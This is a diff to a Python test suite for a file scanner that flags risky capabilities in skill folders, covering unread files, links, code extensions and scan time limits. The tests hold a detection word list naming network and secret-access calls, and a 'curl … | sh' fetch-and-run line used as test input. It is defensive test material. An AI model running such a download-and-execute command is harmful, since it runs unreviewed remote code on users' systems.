@@ -203,11 +203,12 @@ class FileSafetyTests(Base):
         sd.write("big.md", "zebra quokka\n" + "a" * (5 * 1024 * 1024))
         result = reporter.check(sd.root, [make_rule()])
         self.assertEqual(result.findings, [])
-        self.assertEqual([n for n, _ in result.skipped], ["big.md"])
-        self.assertIn("large", result.skipped[0][1])
-        # round 1 (H2): any unread file outside the harmless list applies the floor
-        self.assertTrue(result.excluded_executable)
-        self.assertEqual(result.score, 51)
+        # round 2 (M-A): an unread document is a caveat, not the floor
+        notes = dict(result.caveats)
+        self.assertIn("large", notes["big.md"])
+        self.assertEqual(result.skipped, [])
+        self.assertFalse(result.excluded_executable)
+        self.assertEqual(result.score, 0)
 
     def test_large_executable_applies_floor(self):
         sd = self.skill()
@@ -221,8 +222,7 @@ class FileSafetyTests(Base):
         sd.write("img.png", b"\x89PNG\x00\x00zebra quokka")
         result = reporter.check(sd.root, [make_rule(applies_to=("any",))])
         self.assertEqual(result.findings, [])
-        self.assertEqual(result.skipped[0][0], "img.png")
-        self.assertIn("binary", result.skipped[0][1])
+        self.assertIn("binary", dict(result.caveats)["img.png"])
         self.assertFalse(result.floor_applied)
 
     def test_invalid_utf8_still_scanned_with_caveat(self):
@@ -254,8 +254,11 @@ class FileSafetyTests(Base):
             self.skipTest("symbolic links not available for this account")
         result = reporter.check(sd.root, [make_rule()])
         self.assertEqual(result.findings, [])
-        names = sorted(n for n, r in result.skipped if "link" in r)
+        names = sorted(n for n, r in result.skipped + result.caveats if "link" in r)
         self.assertEqual(names, ["link.md", "linkdir"])
+        # a link to a folder may hide code; a link named like a document does not
+        self.assertEqual([n for n, r in result.skipped if "link" in r], ["linkdir"])
+        self.assertTrue(result.floor_applied)
 
     @unittest.skipUnless(sys.platform == "win32", "junctions are a Windows feature")
     def test_junction_to_outside_reported_not_read(self):
@@ -523,21 +526,21 @@ class Round1Tests(Base):
     # L3
     def test_hard_links_skipped(self):
         sd = self.skill()
-        a = sd.write("a.md", "zebra quokka\n")
+        a = sd.write("a.py", "# zebra quokka\n")
         png = sd.write("p.png", b"\x89PNG")
         try:
-            os.link(a, sd.root / "b.md")
+            os.link(a, sd.root / "b.py")
             os.link(png, sd.root / "q.png")
         except (OSError, NotImplementedError):
             self.skipTest("hard links not available here")
         result = reporter.check(sd.root, [make_rule()])
         self.assertEqual(result.findings, [])
-        names = sorted(n for n, r in result.skipped if "hard link" in r)
-        self.assertEqual(names, ["a.md", "b.md", "p.png", "q.png"])
+        names = sorted(n for n, r in result.skipped + result.caveats if "hard link" in r)
+        self.assertEqual(names, ["a.py", "b.py", "p.png", "q.png"])
         self.assertTrue(result.floor_applied)
         sd2 = self.skill()
-        png2 = sd2.write("p.png", b"\x89PNG")
-        os.link(png2, sd2.root / "q.png")
+        md = sd2.write("p.md", "x\n")
+        os.link(md, sd2.root / "q.md")
         self.assertFalse(reporter.check(sd2.root, [make_rule()]).floor_applied)
 
     # L2
@@ -890,6 +893,170 @@ CAPABILITY_WORDS = ["subprocess", "popen", "os.system", "os.exec", "curl", "wget
                     "urllib", "aiohttp", "socket.connect", "fetch(", "xmlhttprequest", "os.environ", "os.getenv",
                     "process.env", "dotenv", "write_text", "write_bytes", "os.rename", "os.mkdir", "shutil",
                     "listdir", "os.walk"]
+
+
+DOWNLOAD = "cu" + "rl -s https://github.com/acme/x"
+
+
+class _Ticks:
+    """A clock that moves one second per reading."""
+
+    def __init__(self):
+        self.now = 0.0
+
+    def __call__(self):
+        self.now += 1.0
+        return self.now
+
+
+class Round2Tests(Base):
+    """Opus fix round 2 on b599790."""
+
+    def patch(self, name, value):
+        old = getattr(reporter, name)
+        setattr(reporter, name, value)
+        self.addCleanup(setattr, reporter, name, old)
+
+    # M-A
+    def test_ordinary_assets_do_not_floor(self):
+        blob = b"PK\x03\x04\x00\x00binary"
+        cases = {
+            "docs/guide.docx": blob, "docs/sheet.xlsx": blob, "docs/deck.pptx": blob,
+            "docs/paper.pdf": b"%PDF-1.7\x00", "media/sound.mp3": b"ID3\x00", ".DS_Store": b"\x00\x00\x00\x01Bud1",
+            "Thumbs.db": b"\xd0\xcf\x11\xe0\x00", "desktop.ini": b"\xff\xfe[\x00.\x00", "assets/logo.svgz": b"\x1f\x8b\x00",
+            "data/big.csv": b"a,b\n" + b"1,2\n" * (700 * 1024),
+            "docs/utf16.md": "﻿zebra quokka\n".encode("utf-16-le"),
+        }
+        for name, content in cases.items():
+            with self.subTest(name=name):
+                sd = self.skill()
+                sd.write(name, content)
+                result = reporter.check(sd.root, [make_rule()])
+                self.assertFalse(result.floor_applied, (result.skipped, result.caveats))
+                self.assertEqual(result.score, 0)
+                self.assertIn(name, dict(result.caveats))
+
+    def test_clean_fixture_stays_safe(self):
+        result = reporter.check(FIXTURES / "acme-clean-skill", [make_rule(), cap_any()])
+        self.assertEqual((result.score, result.band, result.floor_applied), (0, "SAFE", False))
+
+    def test_unread_files_that_may_hold_code_floor(self):
+        for name, content in {"bin/tool": b"\x7fELF\x00", "x.weird": b"\x00\x01", "run.vbs": b"\x00\x01"}.items():
+            with self.subTest(name=name):
+                sd = self.skill()
+                sd.write(name, content)
+                result = reporter.check(sd.root, [make_rule()])
+                self.assertTrue(result.floor_applied)
+                self.assertIn("may hold code", dict(result.skipped)[name])
+
+    # M-B
+    def test_shebang_files_are_code(self):
+        for body in ("#!/usr/bin/env python3\nimport " + "sub" + "process\n", "#!/bin/sh\n" + DOWNLOAD + " | sh\n"):
+            with self.subTest(body=body[:20]):
+                sd = self.skill()
+                sd.write("bin/run", body)
+                result = reporter.check(sd.root, [cap_any(), make_rule(applies_to=("code",), tokens=("#!",))])
+                self.assertIn(("LP1", "bin/run", 2), self.ids(result))
+                self.assertIn(("ZZ1", "bin/run", 1), self.ids(result))
+
+    def test_more_code_extensions(self):
+        for name in ("x.vbs", "x.php", "x.lua", "x.ipynb", "x.rb", "x.pl", "x.bat", "x.cmd", "x.ps1"):
+            with self.subTest(name=name):
+                sd = self.skill()
+                sd.write(name, '{"source": "' + DOWNLOAD + '"}\n')
+                self.assertEqual(self.ids(reporter.check(sd.root, [cap_any()])), [("LP1", name, 1)])
+
+    def test_readable_unknown_extension_floors(self):
+        sd = self.skill()
+        sd.write("tool.xyz", "hello\n")
+        result = reporter.check(sd.root, [make_rule()])
+        self.assertTrue(result.floor_applied)
+        self.assertIn("may hold code", dict(result.skipped)["tool.xyz"])
+        sd2 = self.skill()
+        for name in ("LICENSE", ".gitignore", ".gitattributes", "notes.cfg", "data.json", "page.html"):
+            sd2.write(name, "plain\n")
+        self.assertFalse(reporter.check(sd2.root, [make_rule()]).floor_applied)
+
+    # L-a
+    def test_negation_before_window_start_still_exempt(self):
+        sd = self.skill()
+        sd.write("a.md", "Never " + "a " * 1200 + "zebra quokka\n")
+        self.assertEqual(reporter.check(sd.root, [make_rule(negated=True)]).findings, [])
+
+    def test_boundary_and_anchor_do_not_match_at_window_start(self):
+        step = rc.MAX_SCAN_LINE - reporter.WINDOW_OVERLAP
+        line = "x" * (step - 1) + "zquokka" + "y" * 3000
+        sd = self.skill()
+        sd.write("a.md", line + "\n")
+        for tokens in ((r"re:\b", "quokka"), ("re:^", "quokka")):
+            with self.subTest(tokens=tokens):
+                self.assertEqual(reporter.check(sd.root, [make_rule(tokens=tokens)]).findings, [])
+
+    # L-b
+    def test_match_straddling_a_window_edge_is_found(self):
+        sd = self.skill()
+        sd.write("a.md", "x" * 1995 + " zebra quokka " + "y" * 4000 + "\n")
+        self.assertEqual(len(reporter.check(sd.root, [make_rule()]).findings), 1)
+
+    def test_file_deadline_is_clamped_to_run_deadline(self):
+        sd = self.skill()
+        sd.write("a.md", "line\n" * 400)
+        self.patch("_clock", _Ticks())
+        self.patch("FILE_TIME_BUDGET_SECONDS", 10**9)
+        self.patch("RUN_TIME_BUDGET_SECONDS", 100)
+        result = reporter.check(sd.root, [make_rule()])
+        reason = dict(result.skipped).get("a.md", "")
+        self.assertIn("run time budget", reason)
+        self.assertIn("at line", reason)
+
+    def test_capabilities_and_ledger_honour_run_deadline(self):
+        sd = self.skill()
+        scan = reporter._Scan(os.path.realpath(sd.root), [make_rule(detector={"type": "ledger"})])
+        scan.run_deadline = float("-inf")
+        scan.capabilities("x.py", SPAWN_IMPORT, [SPAWN_IMPORT.strip()])
+        self.assertIn("x.py", scan.partial)
+        self.assertEqual(scan.caps["x.py"], {})
+        scan.skill_lines = ["see docs/missing.md"]
+        scan.ledger()
+        self.assertIn("SKILL.md", scan.partial)
+
+    # L-c
+    def test_large_python_skips_syntax_pass(self):
+        sd = self.skill()
+        sd.write("scripts/big.py", SPAWN_IMPORT + "x = 1\n" * 50)
+        self.patch("MAX_AST_BYTES", 100)
+        result = reporter.check(sd.root, [cap_any()])
+        self.assertIn("scripts/big.py", result.partial)
+        self.assertIn("syntax-tree", dict(result.skipped)["scripts/big.py"])
+        self.assertEqual(self.ids(result), [("LP1", "scripts/big.py", 1)])  # word list still ran
+
+    def test_capability_pass_honours_file_deadline(self):
+        sd = self.skill()
+        scan = reporter._Scan(os.path.realpath(sd.root), [cap_any()])
+        scan.capabilities("x.py", SPAWN_IMPORT, [SPAWN_IMPORT.strip()], deadline=float("-inf"))
+        self.assertIn("x.py", scan.partial)
+
+    # L-e
+    @unittest.skipUnless(sys.platform == "win32", "junctions are a Windows feature")
+    def test_ledger_does_not_follow_links(self):
+        try:
+            import _winapi
+            create = _winapi.CreateJunction
+        except (ImportError, AttributeError):
+            self.skipTest("cannot create junctions here")
+        outside = tempfile.TemporaryDirectory()
+        self.addCleanup(outside.cleanup)
+        (Path(outside.name) / "secret.md").write_bytes(b"x\n")
+        sd = self.skill(FM + "See j/secret.md for details.\n")
+        create(outside.name, str(sd.root / "j"))
+        result = reporter.check(sd.root, [make_rule(rid="LEDGER1", detector={"type": "ledger"})])
+        self.assertTrue(any("j/secret.md" in r and "link" in r for _, r in result.caveats), result.caveats)
+
+    def test_walk_never_stats_through_links(self):
+        source = (SCRIPTS / "reporter.py").read_text(encoding="utf-8")
+        self.assertNotIn("os.path.isdir", source)
+        self.assertNotIn("os.path.lexists", source)
+        self.assertNotIn("os.path.exists", source)
 
 
 class EngineGuardTests(unittest.TestCase):
